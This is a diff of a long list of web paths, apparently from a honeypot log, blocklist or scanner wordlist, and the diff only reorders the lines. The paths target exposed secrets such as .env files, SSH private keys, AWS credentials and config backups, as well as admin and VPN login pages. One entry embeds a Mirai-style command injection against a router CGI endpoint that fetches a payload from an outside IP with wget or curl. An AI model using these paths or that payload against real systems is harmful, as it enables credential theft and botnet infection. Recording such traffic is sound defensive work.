@@ -82,10 +82,10 @@ wp-config.php.bak
 backup.sql
 crm/.env
 db.sql
+*
 .env.php
 .kube/config
 site.zip
-*
 package-lock.json
 package.json
 yarn.lock
@@ -176,13 +176,13 @@ back/.env
 configuration.json
 data/.env
 env-config.js
+phpinfo
 server.js
 services/.env
 assets/config.json
 bak/.env
 beta/.env
 download/.env
-phpinfo
 saas/.env
 server.key
 temp/.env
@@ -264,10 +264,10 @@ aab8
 .env.uat
 .htpasswd
 configuration.php
+login.html
 .env.swp
 .ssh/id_rsa
 .svn/wc.db
-login.html
 .env.preprod
 .htaccess
 wp-config.php.save
@@ -383,6 +383,7 @@ static../.git/config
 wp-config.php.orig
 ws
 actuator/env
+api/
 assets../.git/config
 cgi-bin/login.cgi
 cms/.git/config
@@ -399,7 +400,6 @@ remote/login
 wp-config.bak
 .env.2
 .git/logs/HEAD
-api/
 conf/.env
 config/aws.yml
 secrets.py
@@ -409,6 +409,7 @@ backend/.env.local
 backup.tar.gz
 downloads/
 local_settings.py
+swagger.json
 .circleci/config.yml
 .ssh/authorized_keys
 RDWeb
@@ -418,7 +419,6 @@ autodiscover/autodiscover.json?@zdi/Powershell
 backup.zip
 config/config.php
 ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
-swagger.json
 www.zip
 .env.copy
 .env.tmp
@@ -498,6 +498,7 @@ api/v1/.env
 app.json
 app/config/.env
 auth.html
+cgi-bin/authLogin.cgi
 config.php.old
 dana-na/nc/nc_gina_ver.txt
 docker/compose/.env
@@ -517,7 +518,6 @@ _layouts/15/error.aspx
 admin/login.asp
 app/settings.py
 autodiscover/autodiscover.xml
-cgi-bin/authLogin.cgi
 config.inc.php.bak
 config/environment.rb
 development/.env
@@ -539,6 +539,7 @@ wsman
 127.0.0.1:801
 ReportServer
 actuator/heapdump
+api/session/properties
 api/settings
 app/etc/env.php
 application-prod.yml
@@ -561,10 +562,10 @@ wp-content/uploads/
 .github/workflows/ci.yml
 .pypirc
 Public/home/js/check.js
+admin/
 api
 api/.env.production
 api/metrics/run
-api/session/properties
 application-prod.properties
 audio/.env
 backend/.git/config
@@ -585,6 +586,7 @@ owa/
 panel/.env
 production/.env
 root/.aws/credentials
+showLogin.cc
 sites/all/libraries/mailchimp/.env
 solr/admin/cores?action=STATUS&wt=json
 solr/admin/info/system
@@ -603,7 +605,6 @@ wp-config.txt
 .ssh/id_ecdsa
 .vscode/.env
 _static/.env
-admin/
 admin/.env.production
 adminer.sql
 airflow.cfg
@@ -626,7 +627,6 @@ php.php
 php_info.php
 redmine/.env
 releases/.env
-showLogin.cc
 sitemaps/.env
 sites/default/settings.php
 tools/.env
@@ -651,6 +651,7 @@ cronlab/.env
 db.php
 en/.env
 exapi/.env
+ext-js/app/common/zld_product_spec.js
 inc/config.php
 includes/config.php
 lab/.env
@@ -658,6 +659,7 @@ psnlink/.env
 register
 rest/applinks/1.0/manifest
 root/.env
+solr/
 sources/.env
 sslvpn_logon.shtml
 tests/.env
@@ -686,6 +688,7 @@ cgi-mod/index.cgi
 config/db.php
 config/mail.php
 connect.php
+console
 credentials.csv
 dana-cached/hc/HostCheckerInstaller.osx
 data.sql
@@ -693,7 +696,6 @@ database.php.bak
 dbconfig.php
 enviroments/.env
 enviroments/.env.production
-ext-js/app/common/zld_product_spec.js
 frontend/.git/config
 functions/.env
 id_dsa
@@ -704,6 +706,7 @@ infophp.php
 install.php
 js/.env
 lib/config.php
+license.txt
 modules/faxnew/lang/
 new/.env.production
 private.key
@@ -717,7 +720,6 @@ script/.env
 scripts/.env
 server/.env.production
 setup.php
-solr/
 sonicui/7/login/
 sslvpn/Login/Login
 sslvpnLogin.html
@@ -798,7 +800,6 @@ configuration.php.bak
 configurations
 configurations.do
 connection.php
-console
 core/Datavase/.env
 cp/.env
 dana-na/auth/url_2/welcome.cgi
@@ -825,13 +826,13 @@ iam/login
 id_rsa.pub
 images/
 index.do
+index.jsp
 jira/secure/Dashboard.jspa
 jsp/index.jsp
 kubeconfig
 laravel/.env.local
 laravel/.env.production
 laravel/.env.staging
-license.txt
 login.action
 logon/LogonPoint/custom.html
 master/.env
@@ -871,12 +872,14 @@ webconsole
 webui/
 wiki
 wordpress/.env
+wp-json
 .config/gcloud/application_default_credentials.json
 .env.bkp
 .env.sendgrid
 .github/.env
 Pipfile.lock
 RDWeb/Pages/
+WebInterface/
 _netrc
 ads.txt
 ai/site-profile.json
@@ -924,7 +927,6 @@ google-credentials.json
 graphiql
 helpdesk/WebObjects/Helpdesk.woa
 horizon
-index.jsp
 k8s/.env
 lambda/.env
 language/en-GB/en-GB.xml
@@ -955,7 +957,6 @@ web/.env.dist
 web/.env.example
 web/.env.production
 web/.env.staging
-wp-json
 wp-json/batch/v1
 xampp/.env
 $(pwd)/*.auto.tfvars
@@ -1009,10 +1010,12 @@ CHANGELOG.txt
 ClientApp/.env
 FIRST_CONFIG/.env
 IPCamDesc.xml
+OA_HTML/AppsLocalLogin.jsp
 Passportjs/.env
 RDWeb/Pages/en-US/login.aspx
+Telerik.Web.UI.WebResource.axd?type=rau
+Web/Auth
 WebApp/js/UI_String.js
-WebInterface/
 _ignition/execute-solution
 _ignition/health-check
 acme-challenge/.env
@@ -1056,6 +1059,7 @@ app_dev.php
 app_nginx_static_path/.env
 application.yaml
 apps/zxtm/login.cgi
+aspera/faspex/
 assets/config.production.json
 assets/img/favicon.ico
 assets/png/favicon-abe32304.png
@@ -1085,6 +1089,7 @@ bucoffea/.env
 c/login
 cdw-backend/.env
 cert.pem
+cf_scripts/scripts/ajax/ckeditor/ckeditor.js
 cgi-bin/info.cgi
 cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff)
 cgi-bin/param.cgi?get_device_conf
@@ -1109,6 +1114,7 @@ crm/.env.local
 crm/.env.production
 crm/.env.staging
 cslu/v1/core/conf
+css/images/PTZOptics_powerby.png
 dashboard/
 dashboard/favicon.ico
 db/.env
@@ -1134,6 +1140,7 @@ eventmanager
 example/.env
 example27-how-to-load-env/sample02/.env
 examples/.env
+favicon-32x32.png
 fileserver/.env
 films/.env
 fog/management/index.php?node=client&sub=logininfo
@@ -1159,7 +1166,10 @@ html/.git/config
 human.aspx?arg12=infotech
 icon/.env
 icons/.env
+icons/sphere1.png
 id_ed25519
+identity
+identity/jsLibs/IdmBrandingBar.js
 image_data/.env
 images/logo.gif
 images/logo.png
@@ -1169,7 +1179,12 @@ includes/.env
 info.asp
 infra/.env
 internal/.env
+internal_forms_authentication
 ise/img/rm-logo_small.png
+jasperserver-pro/login.html
+jasperserver/login.html
+jasperserverTest/login.html
+js/NewWindow_2_all.js
 js/config.js
 keys.json
 kibana/.env
@@ -1188,6 +1203,8 @@ localhost/.env
 locally/.env
 logging/.env
 login.aspx
+login.do
+login/login
 login/login.html
 magento_version
 market/.env.local
@@ -1211,6 +1228,7 @@ openapi.yaml
 opt/.env
 p/login/
 packages/api/.env
+partymgr/control/main
 payment/.env
 pfbe/.env
 phoenix/favicon.ico
@@ -1219,6 +1237,7 @@ preview/.env
 prod/.env.local
 prod/.env.production
 prod/.env.staging
+progs/homepage
 projbackend/.env
 project/.env.local
 project/.env.production
@@ -1259,16 +1278,20 @@ settings.ini
 setup/.env
 shop/.env.local
 shop/.env.production
+sitecore/shell/sitecore.version.xml
 soap
 speed.cloudflare.com:443
 src/config.js
 src/gameprovider-service/.env
+ssi.cgi/Login.htm
 staging/.env.local
 staging/.env.production
 staging/.env.staging
+static/historypage.js
 stats/.env
 status
 stripe/.env
+sugar_version.json
 template.yaml
 terraform/terraform.tfvars.json
 test/.env.local
@@ -1299,6 +1322,7 @@ vpntunnel
 vue/.env
 web/config.php
 web_shell_cmd.gch
+webfig/
 webroot/.env
 webui/.env
 webui/index.html
@@ -1308,6 +1332,8 @@ www.cloudflare.com:443
 www.google.com:443
 xml
 xml/info.xml
+xmldata?item=all
+zabbix/favicon.ico
 ~/.aws/config
 ~/.aws/credentials
 ~/.boto
@@ -1391,18 +1417,15 @@ INSTALL.md
 InstantCV/server/.env
 Kubernetes/.env
 MyAdmin/index.php?lang=en
-OA_HTML/AppsLocalLogin.jsp
 PMA/index.php?lang=en
 Pipfile
 RDWeb/
 README.md
 Remote
 Socketio/.env
-Telerik.Web.UI.WebResource.axd?type=rau
 Thumbs.db
 Travel_form/.env
 WEB-INF/web.xml
-Web/Auth
 __/firebase/init.json
 __ENV.js
 __phpmyadmin/index.php?lang=en
@@ -1480,7 +1503,6 @@ application_default_credentials.json
 apps/web/.env
 appsettings.Development.json
 archive/.env
-aspera/faspex/
 assets/app.js
 assets/index.min.js
 auth/config.json
@@ -1511,7 +1533,6 @@ bootstrap/cache/config.php
 boxes/oracle-vagrant-boxes/OLCNE/.env
 cardea/backend/.env
 cdn/.env
-cf_scripts/scripts/ajax/ckeditor/ckeditor.js
 ch2-mytodo/.env
 ch8-mytodo/.env
 ch8a-mytodo/.env
@@ -1562,7 +1583,6 @@ cpanel/.env
 credentials
 credentials/config.json
 cryo_project/.env
-css/images/PTZOptics_powerby.png
 dashboard/phpinfo.php
 database.json
 database/index.php?lang=en
@@ -1616,7 +1636,6 @@ examples/web/.env
 examples/with-cookie-auth-fauna/.env
 extender.html
 fastlane/.env
-favicon-32x32.png
 favicons/.env
 fhir-api/.env
 firebase.json
@@ -1645,10 +1664,7 @@ htdocs/.git/config
 htpasswd.txt
 hubspot.config
 hubspot.json
-icons/sphere1.png
 id_ecdsa
-identity
-identity/jsLibs/IdmBrandingBar.js
 index.php.bak
 index.php?lang=en
 index.php?rest_route=/batch/v1
@@ -1656,18 +1672,13 @@ index.php~
 index.plx?app=eup
 install/.env
 integration/.env
-internal_forms_authentication
 inventory.ini
 ip.ifconfig.dpdns.org:443
 items/.env
-jasperserver-pro/login.html
-jasperserver/login.html
-jasperserverTest/login.html
 jenkins/.env
 jquery-3.3.1.slim.min.js
 jquery-3.3.2.slim.min.js
 js-plugin/.env
-js/NewWindow_2_all.js
 js/config.json
 key.pem
 keys/config.json
@@ -1679,8 +1690,6 @@ linux/.env
 live/.env
 local.settings.json
 localsettings.php.bak
-login.do
-login/login
 login_up.php
 logs/error.log
 mailman/.env
@@ -1726,7 +1735,6 @@ orientdb-client/.env
 owa/auth/errorFE.aspx?httpCode=500
 packages/web/.env
 pages/.env
-partymgr/control/main
 password/reset
 php-my-admin/index.php?lang=en
 php-myadmin/index.php?lang=en
@@ -1793,7 +1801,6 @@ private.pem
 product/.env
 profile/.env
 program/index.php?lang=en
-progs/homepage
 proxy
 prx/000/http/localhost/login
 public/.env.backup
@@ -1858,7 +1865,6 @@ shared/.env.uat
 shopdb/index.php?lang=en
 signin
 site/.git/config
-sitecore/shell/sitecore.version.xml
 sms.py
 sql/.env
 sql/myadmin/index.php?lang=en
@@ -1881,16 +1887,13 @@ sqlmanager/index.php?lang=en
 src/.env.production
 src/__tests__/__fixtures__/typeScriptProject/.env
 src/__tests__/__fixtures__/typeScriptVisualizeProject/.env
-ssi.cgi/Login.htm
 stackato-pkg/.env
-static/historypage.js
 static/js/config.js
 static/js/main.js.map
 staticfiles/.env
 stripe-credentials.json
 stripe.env
 stylesheets/.env
-sugar_version.json
 superset_config.py
 svelte/.env
 swagger
@@ -1933,7 +1936,6 @@ web/.env.stage
 web/.env.swp
 web/.env.test
 web/.env.uat
-webfig/
 wordpress/wp-login.php
 workplace/home.action
 workspace/.env
@@ -1967,6 +1969,4 @@ www/.env.staging
 www/.env.swp
 www/.env.test
 www/.env.uat
-xmldata?item=all
 xx-final/vue-heroes/.env
-zabbix/favicon.ico
